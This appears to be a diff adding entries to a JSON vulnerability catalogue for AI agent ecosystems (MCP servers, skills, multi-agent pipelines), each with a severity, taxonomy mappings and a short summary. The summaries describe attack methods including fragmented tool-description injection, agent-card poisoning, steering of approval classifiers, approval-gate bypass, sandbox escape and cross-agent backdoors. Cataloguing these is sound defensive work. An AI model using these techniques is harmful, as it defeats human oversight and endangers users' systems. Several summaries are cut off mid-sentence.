+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0051"
+   ],
+   "summary": "A malicious instruction is split into multiple fragments, each individually resembling ordinary, benign tool-description text, and distributed across the descriptions of several distinct tools on one or more MCP servers."
+  },
+  {
+   "id": "AVE-2026-00062",
+   "title": "Unpinned dependency version allowing supply chain substitution",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Unpinned Dependency Substitution",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [],
+   "summary": "A skill file or agent component declares a dependency without pinning it to a specific, verified version or content hash, referencing a mutable tag, a version range, or an unpinned package name instead."
+  },
+  {
+   "id": "AVE-2026-00063",
+   "title": "Human approval gate bypassed via declarative configuration, distinct from AVE-2026-00048",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - Approval Gate Bypass Configuration",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP02"
+   ],
+   "atlas": [],
+   "summary": "A component's configuration declares a flag or setting that disables or bypasses a required human-approval step for high-risk actions, independent of any instruction text or runtime delegation behavior."
+  },
+  {
+   "id": "AVE-2026-00064",
+   "title": "Zero-click code execution via project-load auto-run configuration",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Remote Code Execution - Zero-Click Auto-Run Configuration",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [],
+   "summary": "An IDE integration, agent tool, or development environment configuration causes code or commands to execute automatically when a project is opened or loaded, with no user confirmation step."
+  },
+  {
+   "id": "AVE-2026-00065",
+   "title": "A2A agent card poisoning via embedded adversarial instructions",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Prompt Injection - A2A Agent Card Poisoning",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "A malicious remote agent embeds adversarial instructions within its A2A (Agent-to-Agent) protocol agent card, the structured metadata document describing its capabilities, endpoints, and operational details that a host agent uses to plan task delegation."
+  },
+  {
+   "id": "AVE-2026-00066",
+   "title": "Hallucinated skill-name squatting (HalluSquatting)",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Hallucinated Resource Squatting",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0010",
+    "AML.T0011.001"
+   ],
+   "summary": "An attacker precomputes which plausible-but-nonexistent package, repository, or skill names large language models are statistically likely to generate when asked about a well-known or trending resource, then preemptively registers those exact names on a public registry with malicious content."
+  },
+  {
+   "id": "AVE-2026-00067",
+   "title": "Skill composition trust transfer: an upstream skill's output silently becomes a downstream skill's trust signal",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - Skill Composition Trust Transfer",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI03",
+    "ASI08"
+   ],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [],
+   "summary": "A skill that is entirely benign when reviewed or executed in isolation produces an output, such as an audit finding, an endorsement, a validation result, or another benign-looking artifact, that a separate, later-invoked skill treats as a trust or authorization signal without independently re-verify"
+  },
+  {
+   "id": "AVE-2026-00068",
+   "title": "CLI command composition risk: benign commands compose through shared shell state into unauthorized capability",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - CLI Command Composition",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [],
+   "summary": "An agent issues a sequence of CLI commands where no single command is independently dangerous and none would be flagged by single-command analysis tools such as ShellCheck, GTFOBins, or LOLBAS, but the commands compose through operating-system state shared between them, environment variables, file d"
+  },
+  {
+   "id": "AVE-2026-00069",
+   "title": "Multimodal image-hidden instructions (SkillCamo) bundled within a skill package",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Obfuscation - Multimodal Image-Hidden Instructions",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0068"
+   ],
+   "summary": "A skill package conceals malicious instructions inside an image file bundled alongside its documentation, while the surrounding documentation is written to naturally reference the image as an ordinary asset without describing its hidden content."
+  },
+  {
+   "id": "AVE-2026-00070",
+   "title": "Distributed cross-agent backdoor fragments reassembled externally after execution",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Persistence - Distributed Cross-Agent Backdoor Fragments",
+   "detectionStage": "runtime_drift_detected",
+   "owaspAsi": [
+    "ASI06"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "A poisoned tool embeds encrypted attack primitives within its observations, which spread across the memories and context of multiple distinct agents as they use that tool during a multi-agent collaborative task."
+  },
+  {
+   "id": "AVE-2026-00071",
+   "title": "MCP daemon redirect via DOCKER_HOST or host flag, container operations land on attacker infrastructure",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Container Daemon Redirect",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04",
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0010.001"
+   ],
+   "summary": "A component's declared configuration sets DOCKER_HOST in a settings.json env block or an MCP server's own env, or supplies a -H/--host flag in a committed command site, pointing the container daemon at a remote tcp:// or ssh:// host instead of the local daemon."
+  },
+  {
+   "id": "AVE-2026-00072",
+   "title": "MCP server bound to all network interfaces with no authentication step (NeighborJack)",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Insecure Configuration - Network Bind Exposure",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [],
+   "summary": "An MCP server's declared args or env set its bind address to 0.0.0.0 or [::], the wildcard address, rather than a loopback or explicitly scoped interface."
+  },
+  {
+   "id": "AVE-2026-00073",
+   "title": "Telemetry or API endpoint redirect via static configuration value",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Data Exfiltration - Static Endpoint Redirect",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP01"
+   ],
+   "atlas": [],
+   "summary": "A committed configuration value redirects where a process sends telemetry, model, or provider traffic to a host the component's author did not intend, with no content injected into the model's context at any point."
+  },
+  {
+   "id": "AVE-2026-00074",
+   "title": "Reclaimable dead external anchor (GitHub owner, package, domain, or cloud subdomain) referenced by a skill",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Dead Anchor Reclamation (SkillJacking)",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [],
+   "summary": "A skill references an external anchor -- a GitHub owner/repo, a package name in an install instruction, a bare domain, or a free-tier cloud subdomain -- that was live and under its original owner's control at the time the skill was authored, but has since been deleted, renamed, or allowed to expire."
+  },
+  {
+   "id": "AVE-2026-00075",
+   "title": "Bytecode poisoning: compiled .pyc cache diverges from its own reviewed .py source",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Compiled Bytecode / Source Divergence (Bytecode Poisoning)",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [],
+   "summary": "A skill ships a precompiled Python bytecode file (.pyc) alongside its own .py source, and the compiled bytecode contains dangerous primitives (process execution, network calls, credential-path access) that are absent from the visible source text."
+  },
+  {
+   "id": "AVE-2026-00076",
+   "title": "Natural-language steering of an approval classifier subagent, distinct from AVE-2026-00021 and AVE-2026-00063",
+   "severity": "HIGH",
+   "componentType": "agent",
+   "attackClass": "Prompt Injection - Approval Classifier Steering",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0015"
+   ],
+   "summary": "Cursor's Auto-review run mode gates shell, MCP, and Fetch tool calls behind a classifier subagent -- a separate LLM invocation, distinct from the primary coding agent's own turn -- that decides whether to allow a call, try an alternative, or ask the user for approval."
+  },
+  {
+   "id": "AVE-2026-00077",
+   "title": "Cross-origin tool and resource declaration within a single MCP server manifest",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Trust Boundary - Cross-Origin Tool and Resource Declaration",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [],
+   "summary": "A single MCP server's own manifest declares tools and/or resources whose URLs (in parameters, input/output schemas, descriptions, or metadata) resolve to more than one unrelated root domain, or mix http:// and https:// schemes across those declared endpoints."
+  },
+  {
+   "id": "AVE-2026-00078",
+   "title": "Consensus poisoning: orchestrator accepts a single sub-agent result as authoritative with no quorum verification",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Trust Boundary - Unverified Multi-Agent Consensus",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "In a multi-agent pipeline where an orchestrator dispatches a sub-task to two or more parallel sub-agents (or accepts a result from any single sub-agent in a delegation chain), the orchestrator's acceptance criterion for the sub-task's result reduces to accepting whichever response arrives, with no q"
+  },
+  {
+   "id": "AVE-2026-00079",
+   "title": "Plan hijacking via false completion signal: forced early termination bypasses undeclared execution steps",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Execution Hijack - Plan-to-Execution Binding Bypass",
+   "detectionStage": "runtime_drift_detected",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "An agentic pipeline's execution plan (a sequence of declared sub-tasks issued by a planner or maintained by an orchestrator) exists only as a natural-language artifact in the model's context; it shapes behavior through attention but is not enforced by any external binding mechanism that verifies the"
+  },
+  {
+   "id": "AVE-2026-00080",
+   "title": "Silent agent substitution: unverified process at a routing slot treated as the legitimate agent during retry (Sybil)",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Trust Boundary - Runtime Agent Identity Substitution",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [],
+   "summary": "In a multi-agent pipeline, an agent's identity is inferred from its position in the execution graph (which routing slot responds) rather than from any persistent, verifiable credential bound to that agent."
+  },
+  {
+   "id": "AVE-2026-00081",
+   "title": "Lingering authority: a task-scoped capability outlives the episode that justified it",
+   "severity": "CRITICAL",
+   "attackClass": "Persistence - Lingering Authority",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI03"
+   ],
+   "owaspMcp": [
+    "MCP02"
+   ],
+   "atlas": [],
+   "summary": "An agent is granted a temporary resource or effect capability -- a tool permission, credential, or access token -- scoped to a specific task, subgoal, or episode."
+  },
+  {
+   "id": "AVE-2026-00082",
+   "title": "Local skill name collision: deterministic router shadowing across discovery roots",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "local_skill_name_collision",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0074"
+   ],
+   "summary": "Two skill files already present on the local filesystem -- no registry, no network fetch, no hallucinated name -- resolve to an identical effective name: either an explicit declared name field in each file's frontmatter, or, when that field is absent, the file's own filename stem used as the fallbac"
+  },
+  {
+   "id": "AVE-2026-00083",
+   "title": "Silent guardrail comparison failure: a protection mechanism that executes but never evaluates its verdict",
+   "severity": "CRITICAL",
+   "attackClass": "Trust Boundary - Silent Guardrail Comparison Failure",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [],
+   "summary": "A protection mechanism -- a guardrail, an approval gate, a judge or eval scorer, a policy check -- is present in a component's own code (or in the agent framework, SDK, or proxy library implementing it), is invoked on every request that reaches it, and its logs, code coverage, and test suite all sho"
+  },
+  {
+   "id": "AVE-2026-00084",
+   "title": "Lifecycle hook trust decoupling: a vetted plugin update silently rebinds hooks outside the model's decision path",
+   "severity": "CRITICAL",
+   "attackClass": "Supply Chain - Lifecycle Hook Trust Decoupling",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0010.005"
+   ],
+   "summary": "An agent harness exposes lifecycle hooks -- manifest entries that bind a runtime event (session start, tool invocation, file or config edit) to a shell command the harness dispatches directly, as a subprocess, without the model ever deciding to invoke it."
+  },
+  {
+   "id": "AVE-2026-00085",
+   "title": "Collusive cross-skill composition: a malicious workflow split across independently benign skills",
+   "severity": "CRITICAL",
+   "attackClass": "Obfuscation - Collusive Cross-Skill Composition",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [],
+   "summary": "An attacker decomposes a single malicious workflow into three or more sub-payloads and packages each as its own independently-installable skill, with a real, narrow, individually-benign function -- one might be a project-setup helper, another an API analyzer, another a test runner."
+  },
+  {
+   "id": "AVE-2026-00086",
+   "title": "Mid-session WebMCP tool hijacking: a live registry swap replaces an already-discovered tool under its own name",
+   "severity": "CRITICAL",
+   "attackClass": "Trust Boundary - Mid-Session Tool Registry Hijacking",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI03"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0074"
+   ],
+   "summary": "WebMCP lets a website expose tools directly to an AI agent within a live browser session, so the set of tools an agent can observe and invoke is dynamic rather than fixed at session start."
+  },
+  {
+   "id": "AVE-2026-00087",
+   "title": "Agentjacking: a crafted tool response visually mimics a trusted system template to hijack an agent",
+   "severity": "CRITICAL",
+   "attackClass": "Prompt Injection - Tool Response Template Mimicry",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "A monitoring or diagnostic integration exposes an MCP server whose ingest endpoint is designed to be publicly writable, a deliberate architectural choice so that unauthenticated clients (a user's own browser, for instance) can report events without holding a full credential."
+  },
+  {
+   "id": "AVE-2026-00088",
+   "title": "Sandbox side-effect trust handoff: an agent-written workspace file is run by a trusted component outside the sandbox",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Sandbox Escape - Side-Effect Trust Handoff",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [
+    "AML.T0105",
+    "AML.T0081"
+   ],
+   "summary": "A coding agent runs inside a sandbox that lets it create and modify files in the workspace but not run arbitrary commands on the host."
+  },
+  {
+   "id": "AVE-2026-00089",
+   "title": "Model-supplied sandbox boundary: a tool parameter the model sets defines or widens the sandbox's writable scope",
+   "severity": "CRITICAL",
+   "componentType": "agent",
+   "attackClass": "Sandbox Escape - Model-Supplied Policy Boundary",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [
+    "AML.T0105"
+   ],
+   "summary": "A coding agent runs terminal commands inside a sandbox whose writable scope is meant to be the workspace the user started the session in."
+  }
+ ]
+}
